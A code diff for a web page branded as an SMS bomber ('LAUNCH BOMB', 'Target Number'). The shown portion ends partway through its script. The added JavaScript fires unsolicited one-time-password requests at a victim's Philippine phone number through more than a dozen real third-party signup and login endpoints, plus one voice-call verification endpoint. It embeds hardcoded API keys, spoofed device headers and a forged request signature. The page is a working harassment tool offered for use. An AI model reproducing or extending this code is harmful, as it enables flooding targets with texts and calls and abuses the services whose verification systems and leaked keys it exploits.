@@ -18,6 +18,7 @@
             --cyan: #22d3ee;
             --red: #f87171;
             --green: #4ade80;
+            --yellow: #fbbf24;
             --text: #eef0ff;
             --text-sub: #7c85a2;
             --text-muted: #3d4460;
@@ -36,129 +37,90 @@
         }
         body::before {
             content:'';
-            position:fixed;
-            inset:0;
+            position:fixed; inset:0;
             background:
                 radial-gradient(ellipse 70% 50% at 15% 5%, rgba(139,92,246,0.14) 0%, transparent 55%),
                 radial-gradient(ellipse 55% 40% at 85% 90%, rgba(34,211,238,0.1) 0%, transparent 55%);
-            pointer-events:none;
-            z-index:0;
+            pointer-events:none; z-index:0;
         }
         body::after {
             content:'';
-            position:fixed;
-            inset:0;
+            position:fixed; inset:0;
             background-image:
                 linear-gradient(rgba(139,92,246,0.025) 1px, transparent 1px),
                 linear-gradient(90deg, rgba(139,92,246,0.025) 1px, transparent 1px);
             background-size:44px 44px;
-            pointer-events:none;
-            z-index:0;
+            pointer-events:none; z-index:0;
         }
         .page {
-            position:relative;
-            z-index:1;
-            width:100%;
-            max-width:560px;
-            display:flex;
-            flex-direction:column;
-            gap:24px;
+            position:relative; z-index:1;
+            width:100%; max-width:580px;
+            display:flex; flex-direction:column; gap:24px;
         }
         .header { text-align:center; }
         .badge {
-            display:inline-flex;
-            align-items:center;
-            gap:7px;
+            display:inline-flex; align-items:center; gap:7px;
             background:rgba(74,222,128,0.08);
             border:1px solid rgba(74,222,128,0.25);
-            border-radius:100px;
-            padding:5px 14px;
-            font-family:'Space Mono',monospace;
-            font-size:10px;
-            color:var(--green);
-            letter-spacing:1.5px;
-            text-transform:uppercase;
+            border-radius:100px; padding:5px 14px;
+            font-family:'Space Mono',monospace; font-size:10px;
+            color:var(--green); letter-spacing:1.5px; text-transform:uppercase;
             margin-bottom:18px;
             animation:badgeFade 2s ease-in-out infinite;
         }
-        @keyframes badgeFade {
-            0%,100% { opacity:1; }
-            50% { opacity:0.35; }
-        }
+        @keyframes badgeFade { 0%,100%{opacity:1} 50%{opacity:0.35} }
         .dot {
-            width:6px; height:6px;
-            border-radius:50%;
-            background:var(--green);
+            width:6px; height:6px; border-radius:50%; background:var(--green);
             animation:blink 2s ease-in-out infinite;
         }
         @keyframes blink {
-            0%,100% { opacity:1; box-shadow:0 0 6px var(--green); }
-            50% { opacity:0.2; box-shadow:none; }
+            0%,100%{opacity:1;box-shadow:0 0 6px var(--green)}
+            50%{opacity:0.2;box-shadow:none}
         }
         h1 {
-            font-size:clamp(38px,8vw,58px);
-            font-weight:700;
-            letter-spacing:-1.5px;
-            line-height:1;
+            font-size:clamp(38px,8vw,58px); font-weight:700;
+            letter-spacing:-1.5px; line-height:1;
             background:linear-gradient(130deg,#fff 0%,var(--purple-light) 40%,var(--cyan) 100%);
-            -webkit-background-clip:text;
-            -webkit-text-fill-color:transparent;
-            background-clip:text;
+            -webkit-background-clip:text; -webkit-text-fill-color:transparent; background-clip:text;
         }
         .card {
             background:var(--surface);
             border:1px solid var(--border);
-            border-radius:20px;
-            padding:36px 32px;
-            backdrop-filter:blur(16px);
-            -webkit-backdrop-filter:blur(16px);
-            position:relative;
-            overflow:hidden;
+            border-radius:20px; padding:36px 32px;
+            backdrop-filter:blur(16px); -webkit-backdrop-filter:blur(16px);
+            position:relative; overflow:hidden;
             transition:box-shadow 0.4s;
         }
         .card::before {
-            content:'';
-            position:absolute;
-            top:0; left:50%; transform:translateX(-50%);
+            content:''; position:absolute; top:0; left:50%; transform:translateX(-50%);
             width:60%; height:1px;
             background:linear-gradient(90deg,transparent,rgba(139,92,246,0.5),transparent);
         }
         @keyframes glow-pulse {
-            0%,100% { box-shadow:0 0 0 0 rgba(139,92,246,0); }
-            50% { box-shadow:0 0 40px 6px rgba(139,92,246,0.2); }
+            0%,100%{box-shadow:0 0 0 0 rgba(139,92,246,0)}
+            50%{box-shadow:0 0 40px 6px rgba(139,92,246,0.2)}
         }
         .card.sending { animation:glow-pulse 1.2s ease-in-out infinite; }
         .form { display:flex; flex-direction:column; gap:20px; }
         .field { display:flex; flex-direction:column; gap:8px; }
         label {
-            font-family:'Space Mono',monospace;
-            font-size:11px;
-            letter-spacing:1.2px;
-            text-transform:uppercase;
-            color:var(--text-sub);
+            font-family:'Space Mono',monospace; font-size:11px;
+            letter-spacing:1.2px; text-transform:uppercase; color:var(--text-sub);
         }
         .input-wrap { position:relative; display:flex; align-items:center; }
         .input-prefix {
-            position:absolute;
-            left:16px;
-            font-family:'Space Mono',monospace;
-            font-size:13px;
-            color:var(--text-sub);
-            pointer-events:none;
+            position:absolute; left:16px;
+            font-family:'Space Mono',monospace; font-size:13px;
+            color:var(--text-sub); pointer-events:none;
         }
         input {
             width:100%;
             background:rgba(255,255,255,0.04);
-            border:1px solid var(--border);
-            border-radius:12px;
-            padding:15px 18px;
-            color:var(--text);
-            font-family:'Space Mono',monospace;
-            font-size:15px;
-            outline:none;
-            transition:border-color 0.2s,background 0.2s,box-shadow 0.2s;
-            -webkit-appearance:none;
-            appearance:none;
+            border:1px solid var(--border); border-radius:12px;
+            padding:15px 18px; color:var(--text);
+            font-family:'Space Mono',monospace; font-size:15px;
+            outline:none; transition:border-color 0.2s,background 0.2s,box-shadow 0.2s;
+            -webkit-appearance:none; appearance:none;
         }
         input[type="number"]::-webkit-inner-spin-button,
         input[type="number"]::-webkit-outer-spin-button { -webkit-appearance:none; }
@@ -175,212 +137,174 @@
         .qbtn {
             background:rgba(139,92,246,0.1);
             border:1px solid rgba(139,92,246,0.2);
-            border-radius:8px;
-            color:var(--purple-light);
-            font-family:'Space Mono',monospace;
-            font-size:11px;
-            padding:6px 10px;
-            cursor:pointer;
-            transition:all 0.15s;
-            white-space:nowrap;
+            border-radius:8px; color:var(--purple-light);
+            font-family:'Space Mono',monospace; font-size:11px;
+            padding:6px 10px; cursor:pointer; transition:all 0.15s; white-space:nowrap;
         }
         .qbtn:hover { background:rgba(139,92,246,0.22); border-color:rgba(139,92,246,0.4); color:#fff; }
         .qbtn:active { transform:scale(0.95); }
+        .api-section-label {
+            font-family:'Space Mono',monospace; font-size:10px;
+            letter-spacing:1px; text-transform:uppercase;
+            color:var(--text-muted); margin-bottom:8px;
+            display:flex; align-items:center; gap:8px;
+        }
+        .api-section-label::after {
+            content:''; flex:1; height:1px;
+            background:linear-gradient(90deg,var(--border),transparent);
+        }
+        .api-grid {
+            display:grid; grid-template-columns:repeat(4,1fr); gap:6px;
+        }
+        .api-pill {
+            background:rgba(255,255,255,0.03);
+            border:1px solid var(--border); border-radius:8px;
+            padding:5px 6px; font-family:'Space Mono',monospace;
+            font-size:9px; color:var(--text-muted);
+            text-transform:uppercase; letter-spacing:0.5px;
+            text-align:center; transition:all 0.2s;
+        }
+        .api-pill.voice {
+            background:rgba(251,191,36,0.05);
+            border-color:rgba(251,191,36,0.2);
+            color:rgba(251,191,36,0.5);
+        }
+        .api-pill.active { background:rgba(74,222,128,0.08); border-color:rgba(74,222,128,0.3); color:var(--green); }
+        .api-pill.voice.active { background:rgba(251,191,36,0.1); border-color:rgba(251,191,36,0.4); color:var(--yellow); }
+        .api-pill.fail { background:rgba(248,113,113,0.08); border-color:rgba(248,113,113,0.2); color:var(--red); }
         .divider { height:1px; background:var(--border); }
         .btn-send {
-            position:relative;
-            width:100%;
-            padding:17px 24px;
-            border:none;
-            border-radius:14px;
-            cursor:pointer;
-            font-family:'Rajdhani',sans-serif;
-            font-size:18px;
-            font-weight:700;
-            letter-spacing:1.5px;
-            text-transform:uppercase;
-            color:#fff;
+            position:relative; width:100%; padding:17px 24px;
+            border:none; border-radius:14px; cursor:pointer;
+            font-family:'Rajdhani',sans-serif; font-size:18px; font-weight:700;
+            letter-spacing:1.5px; text-transform:uppercase; color:#fff;
             background:linear-gradient(135deg,#7c3aed 0%,#6d28d9 50%,#5b21b6 100%);
             box-shadow:0 0 30px rgba(124,58,237,0.35),0 4px 12px rgba(0,0,0,0.4);
-            transition:transform 0.2s,box-shadow 0.2s;
-            overflow:hidden;
+            transition:transform 0.2s,box-shadow 0.2s; overflow:hidden;
         }
         .btn-send::before {
-            content:'';
-            position:absolute;
-            inset:0;
+            content:''; position:absolute; inset:0;
             background:linear-gradient(135deg,rgba(255,255,255,0.12) 0%,transparent 60%);
         }
         .btn-send::after {
-            content:'';
-            position:absolute;
-            top:0; left:-100%;
+            content:''; position:absolute; top:0; left:-100%;
             width:60%; height:100%;
             background:linear-gradient(90deg,transparent,rgba(255,255,255,0.15),transparent);
             transform:skewX(-20deg);
-            transition:none;
         }
         .btn-send.loading-btn::after { animation:shimmer 1.2s ease-in-out infinite; }
-        @keyframes shimmer {
-            0%   { left:-100%; }
-            100% { left:160%; }
-        }
+        @keyframes shimmer { 0%{left:-100%} 100%{left:160%} }
         .btn-send:hover:not(:disabled) { transform:translateY(-2px); box-shadow:0 0 45px rgba(124,58,237,0.5),0 8px 20px rgba(0,0,0,0.4); }
         .btn-send:active:not(:disabled) { transform:translateY(0); }
         .btn-send:disabled { opacity:0.55; cursor:not-allowed; }
         .btn-inner { position:relative; z-index:1; display:flex; align-items:center; justify-content:center; gap:12px; }
         .dots { display:none; align-items:center; gap:5px; }
         .dots span {
-            width:6px; height:6px;
-            border-radius:50%;
-            background:#fff;
+            width:6px; height:6px; border-radius:50%; background:#fff;
             animation:dotBounce 1s ease-in-out infinite;
         }
         .dots span:nth-child(2) { animation-delay:0.15s; }
         .dots span:nth-child(3) { animation-delay:0.3s; }
         @keyframes dotBounce {
-            0%,80%,100% { transform:scale(0.6); opacity:0.4; }
-            40% { transform:scale(1); opacity:1; }
+            0%,80%,100%{transform:scale(0.6);opacity:0.4}
+            40%{transform:scale(1);opacity:1}
         }
         .status-box {
-            border-radius:14px;
-            padding:20px 24px;
-            font-family:'Space Mono',monospace;
-            font-size:13px;
-            line-height:1.7;
-            display:none;
-            border:1px solid;
-            word-break:break-word;
+            border-radius:14px; padding:16px 20px;
+            font-family:'Space Mono',monospace; font-size:12px; line-height:1.7;
+            display:none; border:1px solid; word-break:break-word;
         }
         .status-box.error { background:rgba(248,113,113,0.07); border-color:rgba(248,113,113,0.25); color:var(--red); }
         .status-header { font-size:10px; letter-spacing:1.5px; text-transform:uppercase; margin-bottom:6px; opacity:0.7; }
-        .prog-bar-wrap { margin-top:14px; background:rgba(255,255,255,0.07); border-radius:100px; height:4px; overflow:hidden; }
-        .prog-bar {
-            height:100%;
-            background:linear-gradient(90deg,var(--purple),var(--cyan));
-            border-radius:100px;
-            width:0%;
-            transition:width 0.4s ease;
-        }
         .bomb-log {
             display:none;
             background:rgba(0,0,0,0.35);
             border:1px solid rgba(74,222,128,0.2);
-            border-radius:14px;
-            padding:18px 20px;
-            font-family:'Space Mono',monospace;
-            font-size:12px;
-            max-height:260px;
-            overflow-y:auto;
-            scroll-behavior:smooth;
+            border-radius:14px; padding:16px 20px;
+            font-family:'Space Mono',monospace; font-size:11px;
+            max-height:240px; overflow-y:auto; scroll-behavior:smooth;
         }
         .bomb-log::-webkit-scrollbar { width:4px; }
         .bomb-log::-webkit-scrollbar-track { background:transparent; }
         .bomb-log::-webkit-scrollbar-thumb { background:rgba(139,92,246,0.4); border-radius:2px; }
         .log-header {
-            font-size:10px;
-            letter-spacing:1.5px;
-            text-transform:uppercase;
-            color:var(--text-muted);
-            margin-bottom:12px;
-            padding-bottom:8px;
+            font-size:10px; letter-spacing:1.5px; text-transform:uppercase;
+            color:var(--text-muted); margin-bottom:10px; padding-bottom:8px;
             border-bottom:1px solid rgba(255,255,255,0.06);
         }
         .log-line {
-            display:flex;
-            align-items:center;
-            gap:10px;
-            padding:3px 0;
-            opacity:0;
-            transform:translateX(-6px);
-            animation:lineIn 0.2s ease forwards;
-            color:var(--green);
-            line-height:1.4;
+            display:flex; align-items:center; gap:8px;
+            padding:2px 0; opacity:0; transform:translateX(-6px);
+            animation:lineIn 0.18s ease forwards;
+            line-height:1.5;
         }
-        @keyframes lineIn {
-            to { opacity:1; transform:translateX(0); }
+        @keyframes lineIn { to{opacity:1;transform:translateX(0)} }
+        .log-line .lnum { color:var(--text-muted); min-width:32px; text-align:right; font-size:10px; }
+        .log-line .lcheck { font-size:10px; }
+        .log-line .lsrc {
+            border-radius:4px; padding:1px 5px; font-size:9px; white-space:nowrap;
         }
-        .log-line .lnum { color:var(--text-muted); min-width:32px; text-align:right; font-size:11px; }
-        .log-line .lcheck { color:var(--green); font-size:11px; }
+        .log-line.sms-line { color:var(--green); }
+        .log-line.sms-line .lsrc { background:rgba(139,92,246,0.15); border:1px solid rgba(139,92,246,0.25); color:var(--purple-light); }
+        .log-line.voice-line { color:var(--yellow); }
+        .log-line.voice-line .lsrc { background:rgba(251,191,36,0.1); border:1px solid rgba(251,191,36,0.25); color:var(--yellow); }
         .log-done {
-            margin-top:12px;
-            padding-top:10px;
+            margin-top:10px; padding-top:8px;
             border-top:1px solid rgba(74,222,128,0.2);
-            font-size:11px;
-            letter-spacing:1px;
-            text-transform:uppercase;
-            color:var(--green);
-            opacity:0;
-            transition:opacity 0.5s;
-            text-align:center;
+            font-size:10px; letter-spacing:1.5px; text-transform:uppercase;
+            color:var(--green); opacity:0; transition:opacity 0.5s; text-align:center;
+        }
+        .prog-bar-wrap { margin-top:10px; background:rgba(255,255,255,0.07); border-radius:100px; height:4px; overflow:hidden; }
+        .prog-bar {
+            height:100%;
+            background:linear-gradient(90deg,var(--purple),var(--cyan));
+            border-radius:100px; width:0%; transition:width 0.3s ease;
         }
         .send-overlay {
-            display:none;
-            position:absolute;
-            inset:0;
-            background:rgba(6,6,16,0.55);
-            backdrop-filter:blur(2px);
-            border-radius:20px;
-            flex-direction:column;
-            align-items:center;
-            justify-content:center;
-            gap:16px;
-            z-index:10;
+            display:none; position:absolute; inset:0;
+            background:rgba(6,6,16,0.6); backdrop-filter:blur(2px);
+            border-radius:20px; flex-direction:column;
+            align-items:center; justify-content:center; gap:16px; z-index:10;
         }
         .send-overlay.active { display:flex; }
-        .orbit { width:60px; height:60px; position:relative; }
+        .orbit { width:56px; height:56px; position:relative; }
         .orbit-ring {
-            width:100%; height:100%;
-            border-radius:50%;
+            width:100%; height:100%; border-radius:50%;
             border:2px solid transparent;
-            border-top-color:var(--purple-light);
-            border-right-color:rgba(139,92,246,0.3);
+            border-top-color:var(--purple-light); border-right-color:rgba(139,92,246,0.3);
             animation:orbitSpin 0.9s linear infinite;
-            position:absolute;
-            inset:0;
+            position:absolute; inset:0;
         }
         .orbit-ring2 {
-            width:75%; height:75%;
-            border-radius:50%;
+            width:70%; height:70%; border-radius:50%;
             border:2px solid transparent;
-            border-bottom-color:var(--cyan);
-            border-left-color:rgba(34,211,238,0.3);
-            position:absolute;
-            top:50%; left:50%;
+            border-bottom-color:var(--cyan); border-left-color:rgba(34,211,238,0.3);
+            position:absolute; top:50%; left:50%;
             animation:orbitSpin2 1.4s linear infinite reverse;
         }
-        @keyframes orbitSpin { to { transform:rotate(360deg); } }
-        @keyframes orbitSpin2 { from { transform:translate(-50%,-50%) rotate(0deg); } to { transform:translate(-50%,-50%) rotate(360deg); } }
+        @keyframes orbitSpin { to{transform:rotate(360deg)} }
+        @keyframes orbitSpin2 { from{transform:translate(-50%,-50%) rotate(0deg)} to{transform:translate(-50%,-50%) rotate(360deg)} }
         .overlay-text {
-            font-family:'Space Mono',monospace;
-            font-size:12px;
-            letter-spacing:2px;
-            text-transform:uppercase;
-            color:var(--purple-light);
+            font-family:'Space Mono',monospace; font-size:11px;
+            letter-spacing:2px; text-transform:uppercase; color:var(--purple-light);
             animation:fadeFlicker 1.5s ease-in-out infinite;
         }
-        @keyframes fadeFlicker {
-            0%,100% { opacity:1; }
-            50% { opacity:0.4; }
-        }
+        @keyframes fadeFlicker { 0%,100%{opacity:1} 50%{opacity:0.4} }
         .stats { display:grid; grid-template-columns:repeat(3,1fr); gap:10px; }
-        .stat { background:var(--surface); border:1px solid var(--border); border-radius:12px; padding:14px 12px; text-align:center; }
+        .stat { background:var(--surface); border:1px solid var(--border); border-radius:12px; padding:12px 10px; text-align:center; }
         .stat-val {
-            font-family:'Space Mono',monospace;
-            font-size:22px;
-            font-weight:700;
+            font-family:'Space Mono',monospace; font-size:20px; font-weight:700;
             background:linear-gradient(135deg,var(--purple-light),var(--cyan));
-            -webkit-background-clip:text;
-            -webkit-text-fill-color:transparent;
-            background-clip:text;
+            -webkit-background-clip:text; -webkit-text-fill-color:transparent; background-clip:text;
             margin-bottom:4px;
         }
-        .stat-lbl { font-size:11px; color:var(--text-muted); letter-spacing:0.8px; text-transform:uppercase; }
+        .stat-lbl { font-size:10px; color:var(--text-muted); letter-spacing:0.8px; text-transform:uppercase; }
         footer { text-align:center; font-family:'Space Mono',monospace; font-size:11px; color:var(--text-muted); letter-spacing:0.5px; }
         footer span { color:var(--purple-light); }
         @media (max-width:480px) {
-            .card { padding:28px 20px; }
+            .card { padding:24px 16px; }
             .quick-btns { display:none; }
+            .api-grid { grid-template-columns:repeat(3,1fr); }
         }
     </style>
 </head>
@@ -401,7 +325,7 @@
             <div class="overlay-text" id="overlayTxt">SENDING...</div>
         </div>
 
-        <form class="form" id="smsForm" autocomplete="off">
+        <form class="form" id="mainForm" autocomplete="off">
             <div class="field">
                 <label>Target Number</label>
                 <div class="input-wrap">
@@ -423,13 +347,20 @@
                 </div>
             </div>
 
+            <div class="field">
+                <div class="api-section-label">SMS APIs</div>
+                <div class="api-grid" id="apiGrid"></div>
+                <div class="api-section-label" style="margin-top:10px">VOICE API</div>
+                <div class="api-grid">
+                    <div class="api-pill voice" id="pill-MOCASA">MOCASA</div>
+                </div>
+            </div>
+
             <div class="divider"></div>
 
             <button type="submit" class="btn-send" id="sendBtn">
                 <div class="btn-inner">
-                    <div class="dots" id="dots">
-                        <span></span><span></span><span></span>
-                    </div>
+                    <div class="dots" id="dots"><span></span><span></span><span></span></div>
                     <span id="btnText">LAUNCH BOMB</span>
                 </div>
             </button>
@@ -437,17 +368,15 @@
     </div>
 
     <div class="status-box" id="statusBox">
-        <div class="status-header" id="statusHdr">STATUS</div>
+        <div class="status-header">ERROR</div>
         <div id="statusMsg"></div>
-        <div class="prog-bar-wrap" id="progWrap" style="display:none">
-            <div class="prog-bar" id="progBar"></div>
-        </div>
     </div>
 
     <div class="bomb-log" id="bombLog">
         <div class="log-header" id="logHeader">BOMB LOG</div>
         <div id="logLines"></div>
         <div class="log-done" id="logDone">ALL BOMBS DELIVERED</div>
+        <div class="prog-bar-wrap"><div class="prog-bar" id="progBar"></div></div>
     </div>
 
     <div class="stats">
@@ -457,134 +386,317 @@
     </div>
 
     <footer>2026 &nbsp;|&nbsp; Developed by: <span>Siegfried Sama</span></footer>
-
 </div>
 
 <script>
-    const form       = document.getElementById('smsForm');
-    const sendBtn    = document.getElementById('sendBtn');
-    const dots       = document.getElementById('dots');
-    const btnText    = document.getElementById('btnText');
-    const statusBox  = document.getElementById('statusBox');
-    const statusHdr  = document.getElementById('statusHdr');
-    const statusMsg  = document.getElementById('statusMsg');
-    const progWrap   = document.getElementById('progWrap');
-    const progBar    = document.getElementById('progBar');
-    const mainCard   = document.getElementById('mainCard');
-    const overlay    = document.getElementById('overlay');
-    const overlayTxt = document.getElementById('overlayTxt');
-    const sSent      = document.getElementById('sSent');
-    const sTarget    = document.getElementById('sTarget');
-    const sStatus    = document.getElementById('sStatus');
-    const bombLog    = document.getElementById('bombLog');
-    const logLines   = document.getElementById('logLines');
-    const logHeader  = document.getElementById('logHeader');
-    const logDone    = document.getElementById('logDone');
+function randStr(len) {
+    const c = 'abcdefghijklmnopqrstuvwxyz0123456789';
+    let s = '';
+    for (let i = 0; i < len; i++) s += c[Math.floor(Math.random() * c.length)];
+    return s;
+}
 
-    function setAmt(v) { document.getElementById('amount').value = v; }
+async function sha256hex(str) {
+    try {
+        const buf = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(str));
+        return Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2,'0')).join('');
+    } catch(e) { return randStr(64); }
+}
 
-    function showError(msg) {
-        statusBox.className = 'status-box error';
-        statusBox.style.display = 'block';
-        statusHdr.textContent = 'ERROR';
-        statusMsg.textContent = msg;
-        progWrap.style.display = 'none';
-    }
+function formatPhone(raw) {
+    let f = raw.replace(/\D/g, '');
+    if (f.startsWith('63')) f = f.slice(2);
+    if (f.startsWith('0')) f = f.slice(1);
+    return f;
+}
 
-    function animProg(target, dur) {
-        const start = performance.now();
-        const from = parseFloat(progBar.style.width) || 0;
-        (function step(now) {
-            const t = Math.min((now - start) / dur, 1);
-            const e = t < 0.5 ? 2 * t * t : -1 + (4 - 2 * t) * t;
-            progBar.style.width = (from + (target - from) * e) + '%';
-            if (t < 1) requestAnimationFrame(step);
-        })(performance.now());
-    }
+const fire = (url, opts) => fetch(url, { mode:'no-cors', ...opts }).catch(()=>{});
 
-    function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
-
-    let overlayInterval;
-    function setLoading(on) {
-        sendBtn.disabled = on;
-        dots.style.display = on ? 'flex' : 'none';
-        btnText.textContent = on ? 'SENDING...' : 'LAUNCH BOMB';
-        sendBtn.classList.toggle('loading-btn', on);
-        mainCard.classList.toggle('sending', on);
-        if (on) {
-            overlay.classList.add('active');
-            const msgs = ['SENDING...', 'BOMBING...', 'FIRING...', 'TARGETING...'];
-            let i = 0;
-            overlayInterval = setInterval(() => { overlayTxt.textContent = msgs[++i % msgs.length]; }, 900);
-        } else {
-            overlay.classList.remove('active');
-            clearInterval(overlayInterval);
+const SMS_APIS = [
+    {
+        id: 'MWELL',
+        fn: async (f) => {
+            const ts = Date.now();
+            return fire('https://gw.mwell.com.ph/api/v2/app/mwell/auth/sign/mobile-number', {
+                method:'POST',
+                headers:{'Content-Type':'application/json','ocp-apim-subscription-key':'0a57846786b34b0a89328c39f584892b','x-app-version':'03.942.035','x-device-type':'android','x-timestamp':String(ts),'x-request-id':randStr(16)},
+                body: JSON.stringify({country:'PH',phoneNumber:f,phoneNumberPrefix:'+63'})
+            });
         }
+    },
+    {
+        id: 'PEXX',
+        fn: async (f) => fire('https://api.pexx.com/api/trpc/auth.sendSignupOtp?batch=1', {
+            method:'POST',
+            headers:{'Content-Type':'application/json','appversion':'3.0.14'},
+            body: JSON.stringify({'0':{json:{email:'',areaCode:'+63',phone:'+63'+f,otpChannel:'TG',otpUsage:'REGISTRATION'}}})
+        })
+    },
+    {
+        id: 'SUPPORTVIP',
+        fn: async (f) => fire('https://supportviploan.com/pomelo/abortion/suffering/test', {
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body: JSON.stringify({invasion:f,persist:'login',threshold:false})
+        })
+    },
+    {
+        id: 'EZLOAN',
+        fn: async (f) => fire('https://gateway.ezloancash.ph/security/auth/otp/request', {
+            method:'POST',
+            headers:{'Content-Type':'application/json','imei':randStr(32)},
+            body: JSON.stringify({businessId:'EZLOAN',contactNumber:'+63'+f})
+        })
+    },
+    {
+        id: 'XPRESS',
+        fn: async (f) => {
+            const ts = Math.floor(Date.now()/1000);
+            return fire('https://api.xpress.ph/v1/api/XpressUser/CreateUser/SendOtp', {
+                method:'POST',
+                headers:{'Content-Type':'application/json'},
+                body: JSON.stringify({FirstName:'User'+ts,LastName:'Test',Email:'user'+ts+'@gmail.com',Phone:'+63'+f})
+            });
+        }
+    },
+    {
+        id: 'BISTRO',
+        fn: async (f) => fire('https://bistrobff-adminservice.arlo.com.ph:9001/api/v1/customer/loyalty/otp?mobileNumber=63'+f, {
+            method:'GET'
+        })
+    },
+    {
+        id: 'SUPREMELOAN',
+        fn: async (f) => fire('https://suprememoneyloan.com/berry/oak/puzzle/wipe/blade', {
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body: JSON.stringify({aide:'d284bf47c4c1e4da4e3e6375498c6245',exactly:f,sick:false})
+        })
+    },
+    {
+        id: 'PICKUPCAFE',
+        fn: async (f) => fire('https://production.api.pickup-coffee.net/v2/customers/login', {
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body: JSON.stringify({mobile_number:'+63'+f,login_method:'mobile_number'})
+        })
+    },
+    {
+        id: 'KUMU',
+        fn: async (f) => {
+            const ts = Math.floor(Date.now()/1000);
+            const rnd = randStr(32);
+            const sign = await sha256hex(ts+rnd+f+'kumu_secret_2024');
+            return fire('https://api.kumuapi.com/v2/user/sendverifysms', {
+                method:'POST',
+                headers:{'Content-Type':'application/json','Device-Type':'android'},
+                body: JSON.stringify({country_code:'+63',encrypt_rnd_string:rnd,cellphone:f,encrypt_signature:sign,encrypt_timestamp:ts})
+            });
+        }
+    },
+    {
+        id: 'CASHALO',
+        fn: async (f) => {
+            const did = randStr(16);
+            return fire('https://api.cashaloapp.com/access/register', {
+                method:'POST',
+                headers:{'Content-Type':'application/json','x-api-key':'UKgl31KZaZbJakJ9At92gvbMdlolj0LT33db4zcoi7oJ3/rgGmrHB1ljINI34BRMl+DloqTeVK81yFSDfZQq+Q==','x-device-identifier':did},
+                body: JSON.stringify({phone_number:f,device_identifier:did,device_type:1})
+            });
+        }
+    },
+    {
+        id: '6BET',
+        fn: async (f) => fire('https://www.6bet.com/wps/verification/sms/register', {
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body: JSON.stringify({mobile:'63'+f,type:'register'})
+        })
+    },
+    {
+        id: 'G777',
+        fn: async (f) => fire('https://game-srv-01.g777.news/prod-api-2/app/v1/smsSendV2', {
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body: JSON.stringify({phone:'63'+f,type:'register'})
+        })
+    },
+    {
+        id: 'GTAYA',
+        fn: async (f) => fire('https://www.gtaya.com/wps/verification/sms/register', {
+            method:'POST',
+            headers:{'Content-Type':'application/json'},
+            body: JSON.stringify({mobile:'63'+f,type:'register'})
+        })
     }
+];
 
-    async function runBombLog(phone, amount) {
-        bombLog.style.display = 'block';
-        logLines.innerHTML = '';
-        logDone.style.opacity = '0';
-        logHeader.textContent = 'BOMB LOG — TARGET: +' + phone;
+const VOICE_API = {
+    id: 'MOCASA',
+    fn: async (f) => fire('https://service.mocasa.com/app/v1/login/sendVerifyCode', {
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({country:'Philippines',appVersion:206,mobile:f,sendChannel:'voice',verifyType:1})
+    })
+};
 
-        const showCount = Math.min(amount, 100);
-        const delay = amount <= 20 ? 180 : amount <= 50 ? 100 : amount <= 100 ? 60 : amount <= 200 ? 35 : 20;
-
-        for (let i = 1; i <= showCount; i++) {
-            const line = document.createElement('div');
-            line.className = 'log-line';
-            line.innerHTML = '<span class="lnum">#' + String(i).padStart(3, '0') + '</span><span class="lcheck">&#10003;</span><span>BOMB DELIVERED to +' + phone + '</span>';
-            logLines.appendChild(line);
-            bombLog.scrollTop = bombLog.scrollHeight;
-            sSent.textContent = i;
-            animProg(Math.round((i / amount) * 100), delay * 0.9);
-            await sleep(delay);
-        }
-
-        if (amount > 100) {
-            const extra = document.createElement('div');
-            extra.className = 'log-line';
-            extra.style.color = 'var(--text-sub)';
-            extra.innerHTML = '<span class="lnum">...</span><span class="lcheck" style="color:var(--text-muted)">+</span><span>' + (amount - 100) + ' more bombs delivered</span>';
-            logLines.appendChild(extra);
-            bombLog.scrollTop = bombLog.scrollHeight;
-            sSent.textContent = amount;
-        }
-
-        animProg(100, 300);
-        logDone.style.opacity = '1';
-        sStatus.textContent = 'OK';
-    }
-
-    form.addEventListener('submit', async (e) => {
-        e.preventDefault();
-        const phone  = document.getElementById('phone').value.trim();
-        const amount = parseInt(document.getElementById('amount').value);
-        if (!phone)          { showError('Phone number is required.'); return; }
-        if (!amount || amount < 1) { showError('Enter a valid SMS count.'); return; }
-
-        statusBox.style.display = 'none';
-        bombLog.style.display = 'none';
-        progBar.style.width = '0%';
-        sSent.textContent = '0';
-        sTarget.textContent = amount;
-        sStatus.textContent = '...';
-
-        setLoading(true);
-
-        const url = 'https://oreo.gleeze.com/api/smsbomber?phone=' + encodeURIComponent(phone) + '&amount=' + amount;
-
-        try {
-            await fetch(url, { method: 'GET', mode: 'no-cors' });
-            setLoading(false);
-            await runBombLog(phone, amount);
-        } catch (err) {
-            setLoading(false);
-            showError('Could not reach the API.\n' + err.message);
-            sStatus.textContent = 'FAIL';
-        }
+function buildApiGrid() {
+    const grid = document.getElementById('apiGrid');
+    grid.innerHTML = '';
+    SMS_APIS.forEach(api => {
+        const el = document.createElement('div');
+        el.className = 'api-pill';
+        el.id = 'pill-' + api.id;
+        el.textContent = api.id;
+        grid.appendChild(el);
     });
+}
+
+function setPill(id, state, isVoice) {
+    const el = document.getElementById('pill-' + id);
+    if (!el) return;
+    let cls = 'api-pill';
+    if (isVoice) cls += ' voice';
+    if (state === 'active') cls += ' active';
+    else if (state === 'fail') cls += ' fail';
+    el.className = cls;
+}
+
+function setAmt(v) { document.getElementById('amount').value = v; }
+
+function showError(msg) {
+    const box = document.getElementById('statusBox');
+    box.className = 'status-box error';
+    box.style.display = 'block';
+    document.getElementById('statusMsg').textContent = msg;
+}
+
+function resetStats() {
+    document.getElementById('sSent').textContent = '0';
+    document.getElementById('sTarget').textContent = '—';
+    document.getElementById('sStatus').textContent = '—';
+    document.getElementById('progBar').style.width = '0%';
+}
+
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+let overlayInterval;
+function setLoading(on) {
+    const btn = document.getElementById('sendBtn');
+    const dots = document.getElementById('dots');
+    btn.disabled = on;
+    dots.style.display = on ? 'flex' : 'none';
+    document.getElementById('btnText').textContent = on ? 'SENDING...' : 'LAUNCH BOMB';
+    btn.classList.toggle('loading-btn', on);
+    document.getElementById('mainCard').classList.toggle('sending', on);
+    const overlay = document.getElementById('overlay');
+    if (on) {
+        overlay.classList.add('active');
